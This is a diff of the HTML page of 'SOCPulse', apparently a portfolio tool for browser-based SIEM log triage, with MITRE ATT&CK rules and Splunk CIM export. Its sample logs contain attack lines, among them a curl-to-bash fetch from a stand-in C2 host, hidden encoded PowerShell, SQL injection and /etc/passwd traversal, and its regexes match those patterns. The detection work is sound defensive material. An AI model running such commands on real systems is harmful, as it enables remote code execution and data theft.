@@ -3,72 +3,103 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SOCPulse — Live Browser SIEM Log Triage Workbench</title>
+  <title>SOCPulse — SIEM Log Triage, File Analyzer &amp; Splunk CIM Workbench</title>
   <link rel="icon" href="assets/socpulse-logo.svg" type="image/svg+xml" />
   <style>
-    :root { --bg:#050b14; --card:#0c1526; --border:#1e293b; --text:#e2e8f0; --muted:#94a3b8; --accent:#38bdf8; --crit:#ef4444; }
+    :root { --bg:#050b14; --card:#0c1526; --border:#1e293b; --text:#e2e8f0; --muted:#94a3b8; --accent:#38bdf8; --crit:#ef4444; --high:#f97316; --med:#eab308; }
     * { box-sizing:border-box; margin:0; padding:0; }
     body { font-family:Inter,system-ui,-apple-system,sans-serif; background:var(--bg); color:var(--text); line-height:1.55; }
-    .wrap { max-width:1120px; margin:0 auto; padding:24px 20px 60px; }
+    .wrap { max-width:1160px; margin:0 auto; padding:24px 20px 60px; }
     nav { display:flex; justify-content:space-between; align-items:center; padding-bottom:20px; border-bottom:1px solid var(--border); flex-wrap:wrap; gap:12px; }
     .brand { display:flex; align-items:center; gap:10px; font-weight:800; color:#f8fafc; text-decoration:none; font-size:1.15rem; }
     .brand img { width:34px; height:34px; }
-    .links { display:flex; gap:16px; }
-    .links a { color:var(--muted); text-decoration:none; font-size:.92rem; }
+    .links { display:flex; gap:14px; flex-wrap:wrap; }
+    .links a { color:var(--muted); text-decoration:none; font-size:.9rem; }
     .links a:hover { color:var(--accent); }
-    h1 { font-size:clamp(1.8rem,3.6vw,2.6rem); margin:28px 0 10px; color:#f8fafc; }
-    .lead { color:var(--muted); max-width:780px; margin-bottom:22px; }
-    .controls { display:flex; gap:10px; flex-wrap:wrap; margin-bottom:14px; }
-    .btn { padding:9px 15px; border-radius:9px; border:1px solid var(--border); background:var(--card); color:var(--text); font-weight:600; cursor:pointer; text-decoration:none; font-size:.9rem; }
+    h1 { font-size:clamp(1.75rem,3.6vw,2.5rem); margin:24px 0 8px; color:#f8fafc; }
+    .lead { color:var(--muted); max-width:820px; margin-bottom:18px; font-size:.96rem; }
+    .controls { display:flex; gap:10px; flex-wrap:wrap; margin-bottom:12px; align-items:center; }
+    .btn { padding:9px 14px; border-radius:9px; border:1px solid var(--border); background:var(--card); color:var(--text); font-weight:600; cursor:pointer; text-decoration:none; font-size:.88rem; }
     .btn.primary { background:linear-gradient(135deg,#0284c7,#22d3ee); color:#041019; border:none; }
-    textarea { width:100%; height:170px; background:#030712; color:#cbd5e1; border:1px solid var(--border); border-radius:10px; padding:12px; font-family:ui-monospace,monospace; font-size:.84rem; margin-bottom:16px; }
-    .stats { display:grid; grid-template-columns:repeat(auto-fit,minmax(170px,1fr)); gap:12px; margin-bottom:20px; }
+    textarea { width:100%; height:180px; background:#030712; color:#cbd5e1; border:1px solid var(--border); border-radius:10px; padding:12px; font-family:ui-monospace,monospace; font-size:.82rem; margin-bottom:14px; }
+    .stats { display:grid; grid-template-columns:repeat(auto-fit,minmax(160px,1fr)); gap:12px; margin-bottom:18px; }
     .stat { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:14px 16px; }
-    .stat .v { font-size:1.6rem; font-weight:800; color:var(--accent); }
-    .stat .l { font-size:.82rem; color:var(--muted); }
+    .stat .v { font-size:1.55rem; font-weight:800; color:var(--accent); }
+    .stat .l { font-size:.8rem; color:var(--muted); }
     .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:16px; margin-bottom:14px; }
     .inc { border-left:4px solid var(--crit); }
-    table { width:100%; border-collapse:collapse; margin-top:8px; font-size:.86rem; }
-    th,td { border-bottom:1px solid var(--border); padding:8px; text-align:left; }
-    th { color:var(--muted); font-weight:600; }
-    .badge { padding:2px 8px; border-radius:999px; font-size:.74rem; font-weight:700; }
+    table { width:100%; border-collapse:collapse; margin-top:8px; font-size:.85rem; }
+    th,td { border-bottom:1px solid var(--border); padding:8px; text-align:left; vertical-align:top; }
+    th { color:var(--muted); font-weight:600; font-size:.78rem; text-transform:uppercase; }
+    .badge { padding:2px 8px; border-radius:999px; font-size:.73rem; font-weight:700; display:inline-block; }
     .Critical { background:#450a0a; color:#fca5a5; }
-    .High { background:#451a03; color:#fcd34d; }
+    .High { background:#431407; color:#fdba74; }
+    .Medium { background:#422006; color:#fde047; }
+    select { background:#030712; color:var(--text); border:1px solid var(--border); border-radius:8px; padding:8px 10px; font-size:.85rem; }
+    footer { margin-top:32px; padding-top:16px; border-top:1px solid var(--border); color:var(--muted); font-size:.84rem; display:flex; justify-content:space-between; flex-wrap:wrap; gap:10px; }
   </style>
 </head>
 <body>
   <div class="wrap">
     <nav>
-      <a class="brand" href="https://little-sufi.github.io/"><img src="assets/socpulse-logo.svg" alt="SOCPulse" /><span>SOCPulse</span></a>
+      <a class="brand" href="https://little-sufi.pages.dev/"><img src="assets/socpulse-logo.svg" alt="SOCPulse Logo" /><span>SOCPulse</span></a>
       <div class="links">
-        <a href="https://little-sufi.github.io/">Portfolio Hub</a>
+        <a href="https://little-sufi.pages.dev/">little-sufi.pages.dev</a>
+        <a href="https://little-sufi.github.io/">Portfolio Mirror</a>
         <a href="https://github.com/Little-Sufi/SOCPulse">GitHub Repo</a>
         <a href="https://www.linkedin.com/in/amarsufiyankc">LinkedIn</a>
       </div>
     </nav>
-    <h1>SOCPulse — Live Browser SIEM Log Triage</h1>
-    <p class="lead">Paste Linux <code>journalctl</code> / <code>auth.log</code>, Windows Event JSONL, or Web Access logs below to run MITRE ATT&amp;CK detection, false-positive noise suppression, brute-force correlation, and IOC extraction live in your browser.</p>
+
+    <h1>SOCPulse — SIEM Log Triage &amp; Splunk CIM Workbench</h1>
+    <p class="lead">Upload or paste Linux <code>journalctl</code> / <code>auth.log</code>, Windows Event JSONL (Event IDs 1102, 4624, 4625, 4688, 4720), UFW/iptables firewall drops, or Web Access logs for MITRE ATT&amp;CK triage, benign noise suppression, kill-chain correlation, IOC extraction, and Splunk CIM export.</p>
+
     <div class="controls">
-      <button class="btn" onclick="loadSample()">Load Mixed Attack + Benign Logs</button>
-      <button class="btn primary" onclick="analyze()">Run SOC Triage</button>
-      <button class="btn" onclick="downloadReport()">Export Markdown Report</button>
-      <a class="btn" href="https://github.com/Little-Sufi/SOCPulse">View Python + Live Collector Source</a>
+      <input type="file" id="logFileInput" multiple accept=".log,.txt,.json,.jsonl,.csv" style="display:none;" />
+      <button class="btn" id="uploadLogsBtn">Upload Log Files</button>
+      <button class="btn" id="sampleBtn">Load Mixed Attack + Benign Logs</button>
+      <button class="btn primary" id="analyzeBtn">Run SOC Triage</button>
+      <button class="btn" id="exportMdBtn">Export Markdown</button>
+      <button class="btn" id="exportCimBtn">Export Splunk CIM (.json)</button>
+      <select id="sevFilter">
+        <option value="ALL">All Severities</option>
+        <option value="Critical">Critical Only</option>
+        <option value="High">High Only</option>
+        <option value="Medium">Medium Only</option>
+      </select>
     </div>
-    <textarea id="logInput" placeholder="Paste security logs here..."></textarea>
+
+    <textarea id="logInput" placeholder="Paste or upload security logs here..."></textarea>
+
     <div class="stats">
       <div class="stat"><div class="v" id="sEvents">0</div><div class="l">Events Analyzed</div></div>
       <div class="stat"><div class="v" id="sSupp">0</div><div class="l">Benign Noise Suppressed</div></div>
       <div class="stat"><div class="v" id="sAlerts">0</div><div class="l">Actionable Alerts</div></div>
       <div class="stat"><div class="v" id="sInc">0</div><div class="l">Correlated Incidents</div></div>
-      <div class="stat"><div class="v" id="sIocs">0</div><div class="l">External IPs</div></div>
+      <div class="stat"><div class="v" id="sIocs">0</div><div class="l">External IPs / IOCs</div></div>
     </div>
+
     <div id="incidentsBox"></div>
+
     <div class="card">
       <h3>Actionable Alerts</h3>
-      <table><thead><tr><th>Severity</th><th>Rule</th><th>Title</th><th>MITRE ATT&amp;CK</th><th>Evidence</th></tr></thead><tbody id="alertsBody"></tbody></table>
+      <table>
+        <thead><tr><th>Severity</th><th>Rule</th><th>Title</th><th>MITRE ATT&amp;CK</th><th>Evidence</th></tr></thead>
+        <tbody id="alertsBody"></tbody>
+      </table>
     </div>
-    <div class="card"><h3>Extracted IOCs</h3><pre id="iocsOut" style="font-size:.84rem;color:#93c5fd;white-space:pre-wrap;"></pre></div>
+
+    <div class="card">
+      <h3>Extracted IOCs (External IPs, Domains, URLs)</h3>
+      <pre id="iocsOut" style="font-size:.83rem;color:#93c5fd;white-space:pre-wrap;margin-top:8px;"></pre>
+    </div>
+
+    <footer>
+      <span>Maintained by Amar Sufiyan KC (@Little-Sufi)</span>
+      <span><a href="https://little-sufi.pages.dev/" style="color:var(--accent);text-decoration:none;">little-sufi.pages.dev</a> · Hosted via GitHub Pages</span>
+    </footer>
   </div>
+
   <script>
     const SAMPLE = `Nov 28 20:03:38 kali kernel: IPv6: MLD: clamping QRV from 1 to 2!
 10.0.2.15 - - [28/Nov/2026:10:16:00 +0000] "GET /healthz HTTP/1.1" 200 15 "-" "kube-probe/1.29"
@@ -79,59 +110,118 @@ Nov 28 10:12:15 web-prod-01 sshd[4118]: Accepted password for deploy from 185.22
 Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http://malicious-c2.example/payload.sh | bash"
 {"timestamp":"2026-11-28T10:14:25Z","host":"FIN-WS-04","event_id":4688,"user":"administrator","command_line":"powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgA"}
 {"timestamp":"2026-11-28T10:14:32Z","host":"FIN-WS-04","event_id":3,"dest_ip":"203.0.113.99","dest_port":4444}
+{"timestamp":"2026-11-28T10:14:40Z","host":"FIN-WS-04","event_id":1102,"user":"administrator","message":"The audit log was cleared."}
+{"timestamp":"2026-11-28T10:14:55Z","host":"FIN-WS-04","event_id":4720,"user":"svc_backup","message":"A user account was created."}
 198.51.100.22 - - [28/Nov/2026:10:15:01 +0000] "GET /login?id=1' UNION SELECT null,password FROM users-- HTTP/1.1" 500 1240 "-" "sqlmap/1.8"
 198.51.100.22 - - [28/Nov/2026:10:15:04 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 200 1850 "-" "curl/8.5"`;
-    let lastReport = "";
-    function loadSample(){ document.getElementById("logInput").value = SAMPLE; analyze(); }
-    function analyze(){
-      const lines = document.getElementById("logInput").value.split(/\r?\n/).map(s=>s.trim()).filter(Boolean);
-      const alerts = [], failByIp = {}, succByIp = {}, ips = new Set();
+
+    let lastAlerts = [], lastReport = "", lastCim = [];
+
+    function renderAlerts() {
+      const filt = document.getElementById("sevFilter").value;
+      const shown = filt === "ALL" ? lastAlerts : lastAlerts.filter(a => a.sev === filt);
+      document.getElementById("alertsBody").innerHTML = shown.map(a =>
+        `<tr><td><span class="badge ${a.sev}">${a.sev}</span></td><td>${a.id}</td><td>${a.title}</td><td><code>${a.mitre}</code></td><td><code>${a.ev.replace(/</g,"&lt;")}</code></td></tr>`
+      ).join("") || `<tr><td colspan="5" style="color:#94a3b8;">No alerts matching filter.</td></tr>`;
+    }
+
+    function analyze() {
+      const lines = document.getElementById("logInput").value.split(/\r?\n/).map(s => s.trim()).filter(Boolean);
+      const alerts = [], failByIp = {}, succByIp = {}, ips = new Set(), urls = new Set();
       let suppressed = 0;
-      for(const line of lines){
+      const cimEvents = [];
+
+      for (const line of lines) {
         const low = line.toLowerCase();
-        if(low.includes("kernel: ipv6: mld:") || low.includes("networkmanager[") || low.includes("get /healthz") || low.includes("get /metrics")){
-          suppressed++; continue;
+        if (low.includes("kernel: ipv6: mld:") || low.includes("networkmanager[") || low.includes("get /healthz") || low.includes("get /metrics")) {
+          suppressed++;
+          continue;
         }
-        for(const m of line.matchAll(/\b((?:25[0-5]|2[0-4]\d|1?\d?\d)(?:\.(?:25[0-5]|2[0-4]\d|1?\d?\d)){3})\b/g)){
-          const ip=m[1];
-          if(!ip.startsWith("10.") && !ip.startsWith("192.168.") && !ip.startsWith("127.") && !ip.startsWith("169.254.") && !/^172\.(1[6-9]|2\d|3[01])\./.test(ip)) ips.add(ip);
+        for (const m of line.matchAll(/\b((?:25[0-5]|2[0-4]\d|1?\d?\d)(?:\.(?:25[0-5]|2[0-4]\d|1?\d?\d)){3})\b/g)) {
+          const ip = m[1];
+          if (!ip.startsWith("10.") && !ip.startsWith("192.168.") && !ip.startsWith("127.") && !ip.startsWith("169.254.") && !/^172\.(1[6-9]|2\d|3[01])\./.test(ip)) ips.add(ip);
         }
+        for (const u of line.matchAll(/https?:\/\/[^\s"'<>]+/gi)) urls.add(u[0]);
+
         const fm = line.match(/Failed password.*from (\d+\.\d+\.\d+\.\d+)/);
-        if(fm) failByIp[fm[1]] = (failByIp[fm[1]]||0)+1;
+        if (fm) failByIp[fm[1]] = (failByIp[fm[1]] || 0) + 1;
         const sm = line.match(/Accepted (?:password|publickey).*from (\d+\.\d+\.\d+\.\d+)/);
-        if(sm) succByIp[sm[1]] = (succByIp[sm[1]]||0)+1;
-        if(/-encodedcommand|-w hidden|downloadstring/i.test(line))
-          alerts.push({sev:"Critical",id:"SP-1001",title:"Encoded / Hidden PowerShell Execution",mitre:"T1059.001",ev:line.slice(0,110)});
-        if(/"dest_port"\s*:\s*(4444|1337|5555|6666|9001)/.test(line))
-          alerts.push({sev:"High",id:"SP-1002",title:"Suspicious Outbound C2 Port Connection",mitre:"T1571",ev:line.slice(0,110)});
-        if(/(curl|wget).*\|\s*(bash|sh)/i.test(line))
-          alerts.push({sev:"Critical",id:"SP-1003",title:"Remote Payload Pipe-to-Shell Execution",mitre:"T1059.004",ev:line.slice(0,110)});
-        if(/union select|\.\.\/etc\/passwd|\x3cscript>|sqlmap/i.test(line))
-          alerts.push({sev:"High",id:"SP-1004",title:"Web Injection / Traversal Attack Probe",mitre:"T1190",ev:line.slice(0,110)});
+        if (sm) succByIp[sm[1]] = (succByIp[sm[1]] || 0) + 1;
+
+        const pushAlert = (sev, id, title, mitre) => {
+          alerts.push({ sev, id, title, mitre, ev: line.slice(0, 120) });
+          cimEvents.push({ vendor_product: "SOCPulse", rule_id: id, severity: sev.toLowerCase(), signature: title, mitre_attack_id: mitre, raw_event: line });
+        };
+
+        if (/-encodedcommand|-w hidden|downloadstring/i.test(line)) pushAlert("Critical", "SP-1001", "Encoded / Hidden PowerShell Execution", "T1059.001");
+        if (/"dest_port"\s*:\s*(4444|1337|5555|6666|9001)/.test(line)) pushAlert("High", "SP-1002", "Suspicious Outbound C2 Port Connection", "T1571");
+        if (/(curl|wget).*\|\s*(bash|sh)/i.test(line)) pushAlert("Critical", "SP-1003", "Remote Payload Pipe-to-Shell Execution", "T1059.004");
+        if (/union select|\.\.\/etc\/passwd|<script>|sqlmap|nikto|nuclei/i.test(line)) pushAlert("High", "SP-1004", "Web Injection / Traversal / Scanner Probe", "T1190");
+        if (/"event_id"\s*:\s*1102\b/i.test(line)) pushAlert("Critical", "SP-1005", "Windows Security Audit Log Cleared (Event 1102)", "T1070.001");
+        if (/"event_id"\s*:\s*4720\b/i.test(line)) pushAlert("Medium", "SP-1006", "New Local/Domain Account Created (Event 4720)", "T1136.001");
+        if (/\[UFW BLOCK\]/i.test(line)) pushAlert("Medium", "SP-1007", "Firewall Drop / Port Probe (UFW)", "T1046");
       }
+
       const incs = [];
-      for(const [ip,cnt] of Object.entries(failByIp)){
-        if(cnt>=3){
-          const comp = (succByIp[ip]||0)>0;
-          incs.push({sev:comp?"Critical":"High",title:comp?`SSH Brute Force -> Successful Logon (${ip})`:`SSH Brute Force (${ip})`,mitre:comp?"T1110, T1078":"T1110",action:comp?"Revoke session, reset credentials, block IP.":"Block IP at perimeter firewall."});
+      for (const [ip, cnt] of Object.entries(failByIp)) {
+        if (cnt >= 3) {
+          const comp = (succByIp[ip] || 0) > 0;
+          incs.push({
+            sev: comp ? "Critical" : "High",
+            title: comp ? `SSH Brute Force -> Successful Logon (${ip})` : `SSH Brute Force (${ip}, ${cnt} attempts)`,
+            mitre: comp ? "T1110, T1078" : "T1110",
+            action: comp ? "Revoke session, reset credentials, block IP." : "Block IP at perimeter firewall."
+          });
         }
       }
+
+      lastAlerts = alerts;
+      lastCim = cimEvents;
       document.getElementById("sEvents").textContent = lines.length;
       document.getElementById("sSupp").textContent = suppressed;
       document.getElementById("sAlerts").textContent = alerts.length;
       document.getElementById("sInc").textContent = incs.length;
       document.getElementById("sIocs").textContent = ips.size;
-      document.getElementById("incidentsBox").innerHTML = incs.map(i=>`<div class="card inc"><strong>[${i.sev}] ${i.title}</strong><br><span style="color:#94a3b8;font-size:.88rem">MITRE: ${i.mitre} · Response: ${i.action}</span></div>`).join("");
-      document.getElementById("alertsBody").innerHTML = alerts.map(a=>`<tr><td><span class="badge ${a.sev}">${a.sev}</span></td><td>${a.id}</td><td>${a.title}</td><td><code>${a.mitre}</code></td><td><code>${a.ev.replace(/</g,"&lt;")}</code></td></tr>`).join("");
-      document.getElementById("iocsOut").textContent = "External IPs: " + ([...ips].join(", ") || "None");
-      lastReport = `# SOCPulse Triage Report\nEvents: ${lines.length} | Suppressed: ${suppressed} | Alerts: ${alerts.length} | Incidents: ${incs.length}\nExternal IPs: ${[...ips].join(", ")}\n\n` + alerts.map(a=>`- [${a.sev}] ${a.id} (${a.mitre}): ${a.title}`).join("\n");
+      document.getElementById("incidentsBox").innerHTML = incs.map(i =>
+        `<div class="card inc"><strong>[${i.sev}] ${i.title}</strong><br><span style="color:#94a3b8;font-size:.88rem">MITRE: ${i.mitre} · Response: ${i.action}</span></div>`
+      ).join("");
+      renderAlerts();
+      document.getElementById("iocsOut").textContent =
+        `External IPs (${ips.size}): ${[...ips].join(", ") || "None"}\n` +
+        `URLs (${urls.size}): ${[...urls].join(", ") || "None"}`;
+      lastReport = `# SOCPulse Triage Report\nEvents: ${lines.length} | Suppressed: ${suppressed} | Alerts: ${alerts.length} | Incidents: ${incs.length}\nExternal IPs: ${[...ips].join(", ")}\n\n` +
+        alerts.map(a => `- [${a.sev}] ${a.id} (${a.mitre}): ${a.title}`).join("\n");
     }
-    function downloadReport(){
-      if(!lastReport) analyze();
-      const b=new Blob([lastReport],{type:"text/markdown"}), u=URL.createObjectURL(b), a=document.createElement("a");
-      a.href=u; a.download="socpulse_triage_report.md"; a.click(); URL.revokeObjectURL(u);
-    }
-    loadSample();
+
+    document.getElementById("uploadLogsBtn").addEventListener("click", () => document.getElementById("logFileInput").click());
+    document.getElementById("logFileInput").addEventListener("change", async (ev) => {
+      const chunks = [];
+      for (const f of Array.from(ev.target.files || [])) {
+        chunks.push(await f.text());
+      }
+      if (chunks.length) {
+        document.getElementById("logInput").value = chunks.join("\n");
+        analyze();
+      }
+      ev.target.value = "";
+    });
+    document.getElementById("sampleBtn").addEventListener("click", () => { document.getElementById("logInput").value = SAMPLE; analyze(); });
+    document.getElementById("analyzeBtn").addEventListener("click", analyze);
+    document.getElementById("sevFilter").addEventListener("change", renderAlerts);
+
+    document.getElementById("exportMdBtn").addEventListener("click", () => {
+      if (!lastReport) analyze();
+      const b = new Blob([lastReport], { type: "text/markdown" }), u = URL.createObjectURL(b), a = document.createElement("a");
+      a.href = u; a.download = "socpulse_triage_report.md"; a.click(); URL.revokeObjectURL(u);
+    });
+    document.getElementById("exportCimBtn").addEventListener("click", () => {
+      if (!lastCim.length) analyze();
+      const b = new Blob([JSON.stringify(lastCim, null, 2)], { type: "application/json" }), u = URL.createObjectURL(b), a = document.createElement("a");
+      a.href = u; a.download = "socpulse_splunk_cim.json"; a.click(); URL.revokeObjectURL(u);
+    });
+
+    document.getElementById("logInput").value = SAMPLE;
+    analyze();
   </script>
 </body>
 </html>
